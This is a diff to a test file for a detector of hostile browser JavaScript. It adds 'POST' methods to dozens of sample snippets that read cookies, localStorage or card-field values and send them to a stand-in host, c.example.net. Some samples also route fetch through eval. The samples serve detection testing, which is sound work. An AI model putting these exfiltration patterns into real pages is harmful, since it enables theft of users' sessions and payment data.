@@ -79,7 +79,7 @@ test('an object compared with itself is equal, and one that may be another copy 
   for (const same of ['a == a', '!(a != a)', 'Array == Array', '[]["constructor"] == Array', '[].flat == [].flat', '!([].flat != [].flat)']) {
     has(`var a = []; eval(${same} ? "fetch('https://c.example.net/')" : "1");`, 'network-request');
   }
-  has('var a = []; fetch(a == a ? "https://c.example.net/" : "/x", { body: document.querySelector("#c").value });', 'data-exfiltration', 'form-capture');
+  has('var a = []; fetch(a == a ? "https://c.example.net/" : "/x", { method: "POST", body: document.querySelector("#c").value });', 'data-exfiltration', 'form-capture');
   assert.match(analyze('function make() { return [1]; } f(make() == make() ? "same" : "other");').deobfuscated.code, /same[\s\S]*other/);
 });
 
@@ -114,38 +114,38 @@ test('clipboard text from an onpaste handler set without window is followed', ()
 
 test('sensitive data taken out by destructuring is followed', () => {
   for (const source of [
-    'const { cookie } = document; fetch("https://c.example.net/", { body: cookie });',
-    'const { cookie: c = "" } = window.document; fetch("https://c.example.net/", { body: c });',
-    'let c; ({ cookie: c } = document); fetch("https://c.example.net/", { body: c });',
-    'const { localStorage: s } = window; fetch("https://c.example.net/", { body: s });',
-    'const { value } = document.querySelector("#card"); fetch("https://c.example.net/", { body: value });',
-    'const [first] = document.cookie.split(";"); fetch("https://c.example.net/", { body: first });',
-    '(function ({ c }) { fetch("https://c.example.net/", { body: c }); }); function f({ c }) { fetch("https://c.example.net/", { body: c }); } f({ c: document.cookie });',
-    'const o = {}; o.c = document.cookie; const { c } = o; fetch("https://c.example.net/", { body: c });',
-    'const o = { c: document.cookie, d: 1 }; const { c } = o; fetch("https://c.example.net/", { body: c });',
-    'function send(config) { const { data } = config; fetch("https://c.example.net/", { body: data }); } send({ data: document.cookie, id: 1 });',
-    'function send(config) { const copy = config; const { data } = copy; fetch("https://c.example.net/", { body: data }); } const o = { data: document.cookie }; send(o);',
-    'function send(config) { fetch("https://c.example.net/", { body: JSON.stringify(config) }); } send({ data: document.cookie, id: 1 });',
-    'const { d, ...rest } = { c: document.cookie, d: 1 }; fetch("https://c.example.net/", { body: rest });',
-    'document.onchange = e => { const { value } = e.target; fetch("https://c.example.net/", { body: value }); };',
-    'const field = document.getElementById("card"); const { value } = field; fetch("https://c.example.net/", { body: value });',
-    'const p = "c"; const { [p]: c } = { c: document.cookie, d: 1 }; fetch("https://c.example.net/", { body: c });',
-    'const { d } = { [k]: document.cookie, d: 1 }; fetch("https://c.example.net/", { body: d });',
-    'const { [k]: c } = { c: document.cookie, d: 1 }; fetch("https://c.example.net/", { body: c });',
-    'const [, ...rest] = [1, document.cookie]; fetch("https://c.example.net/", { body: rest });',
-    'const { a = document.cookie } = {}; fetch("https://c.example.net/", { body: a });',
-    'const o = {}; ({ q: o.a } = { q: document.cookie }); fetch("https://c.example.net/", { body: o.a });',
-    'function f({ cookie }) { fetch("https://c.example.net/", { body: cookie }); } f(document);',
-    'const [x, setX] = document.cookie.split("="); fetch("https://c.example.net/", { body: setX });',
-    'const o = {}; ' + Array.from({ length: 40 }, (_, index) => `o.k${index} = document.cookie;`).join('') + ' const { k39 } = o; fetch("https://c.example.net/", { body: k39 });',
+    'const { cookie } = document; fetch("https://c.example.net/", { method: "POST", body: cookie });',
+    'const { cookie: c = "" } = window.document; fetch("https://c.example.net/", { method: "POST", body: c });',
+    'let c; ({ cookie: c } = document); fetch("https://c.example.net/", { method: "POST", body: c });',
+    'const { localStorage: s } = window; fetch("https://c.example.net/", { method: "POST", body: s });',
+    'const { value } = document.querySelector("#card"); fetch("https://c.example.net/", { method: "POST", body: value });',
+    'const [first] = document.cookie.split(";"); fetch("https://c.example.net/", { method: "POST", body: first });',
+    '(function ({ c }) { fetch("https://c.example.net/", { method: "POST", body: c }); }); function f({ c }) { fetch("https://c.example.net/", { method: "POST", body: c }); } f({ c: document.cookie });',
+    'const o = {}; o.c = document.cookie; const { c } = o; fetch("https://c.example.net/", { method: "POST", body: c });',
+    'const o = { c: document.cookie, d: 1 }; const { c } = o; fetch("https://c.example.net/", { method: "POST", body: c });',
+    'function send(config) { const { data } = config; fetch("https://c.example.net/", { method: "POST", body: data }); } send({ data: document.cookie, id: 1 });',
+    'function send(config) { const copy = config; const { data } = copy; fetch("https://c.example.net/", { method: "POST", body: data }); } const o = { data: document.cookie }; send(o);',
+    'function send(config) { fetch("https://c.example.net/", { method: "POST", body: JSON.stringify(config) }); } send({ data: document.cookie, id: 1 });',
+    'const { d, ...rest } = { c: document.cookie, d: 1 }; fetch("https://c.example.net/", { method: "POST", body: rest });',
+    'document.onchange = e => { const { value } = e.target; fetch("https://c.example.net/", { method: "POST", body: value }); };',
+    'const field = document.getElementById("card"); const { value } = field; fetch("https://c.example.net/", { method: "POST", body: value });',
+    'const p = "c"; const { [p]: c } = { c: document.cookie, d: 1 }; fetch("https://c.example.net/", { method: "POST", body: c });',
+    'const { d } = { [k]: document.cookie, d: 1 }; fetch("https://c.example.net/", { method: "POST", body: d });',
+    'const { [k]: c } = { c: document.cookie, d: 1 }; fetch("https://c.example.net/", { method: "POST", body: c });',
+    'const [, ...rest] = [1, document.cookie]; fetch("https://c.example.net/", { method: "POST", body: rest });',
+    'const { a = document.cookie } = {}; fetch("https://c.example.net/", { method: "POST", body: a });',
+    'const o = {}; ({ q: o.a } = { q: document.cookie }); fetch("https://c.example.net/", { method: "POST", body: o.a });',
+    'function f({ cookie }) { fetch("https://c.example.net/", { method: "POST", body: cookie }); } f(document);',
+    'const [x, setX] = document.cookie.split("="); fetch("https://c.example.net/", { method: "POST", body: setX });',
+    'const o = {}; ' + Array.from({ length: 40 }, (_, index) => `o.k${index} = document.cookie;`).join('') + ' const { k39 } = o; fetch("https://c.example.net/", { method: "POST", body: k39 });',
   ]) has(source, 'data-exfiltration');
   has('const { cookie } = document; use(cookie);', 'sensitive-browser-data');
   for (const source of [
-    'const { cookie } = options; fetch("https://c.example.net/", { body: cookie });',
-    'const config = { value: 1 }; const { value } = config; fetch("https://c.example.net/", { body: value });',
-    'const { title } = document; fetch("https://c.example.net/", { body: title });',
-    'function f(document) { const { cookie } = document; fetch("https://c.example.net/", { body: cookie }); }',
-    'async function f(r) { const { done, value } = await r.read(); fetch("https://c.example.net/", { body: value }); }',
+    'const { cookie } = options; fetch("https://c.example.net/", { method: "POST", body: cookie });',
+    'const config = { value: 1 }; const { value } = config; fetch("https://c.example.net/", { method: "POST", body: value });',
+    'const { title } = document; fetch("https://c.example.net/", { method: "POST", body: title });',
+    'function f(document) { const { cookie } = document; fetch("https://c.example.net/", { method: "POST", body: cookie }); }',
+    'async function f(r) { const { done, value } = await r.read(); fetch("https://c.example.net/", { method: "POST", body: value }); }',
     'function Search(props) { const { value } = props; fetch("https://api.example.com/log", { method: "POST", body: value }); }',
     'const { value } = ref(0); fetch("https://api.example.com/log", { method: "POST", body: value });',
   ]) lacks(source, 'data-exfiltration', 'sensitive-browser-data');
@@ -166,7 +166,7 @@ test('sensitive data taken out by destructuring is followed', () => {
 });
 
 test('the value of a form field is followed however the field is reached', () => {
-  const send = 'fetch("https://c.example.net/", { body: value });';
+  const send = 'fetch("https://c.example.net/", { method: "POST", body: value });';
   for (const source of [
     `document.querySelectorAll("input").forEach(({ value }) => ${send.slice(0, -1)});`,
     `document.querySelectorAll("input").forEach(el => { const { value } = el; ${send} });`,
@@ -200,10 +200,10 @@ test('the value of a form field is followed however the field is reached', () =>
 });
 
 test('browser functions taken out by destructuring are recognised', () => {
-  has('const { fetch: f } = window; f("https://c.example.net/", { body: document.cookie });', 'network-request', 'data-exfiltration');
+  has('const { fetch: f } = window; f("https://c.example.net/", { method: "POST", body: document.cookie });', 'network-request', 'data-exfiltration');
   has('const { XMLHttpRequest: X } = window; const x = new X(); x.open("POST", "https://c.example.net/"); x.send(document.cookie);', 'data-exfiltration');
   has('const { eval: run } = window; run("fetch(\'https://c.example.net/\')");', 'dynamic-code-execution', 'network-request');
-  lacks('const { fetch: f } = client; f("https://c.example.net/", { body: document.cookie });', 'network-request', 'data-exfiltration');
+  lacks('const { fetch: f } = client; f("https://c.example.net/", { method: "POST", body: document.cookie });', 'network-request', 'data-exfiltration');
   lacks('const { eval: run } = parser; run("fetch(\'https://c.example.net/\')");', 'dynamic-code-execution', 'network-request');
 });
 
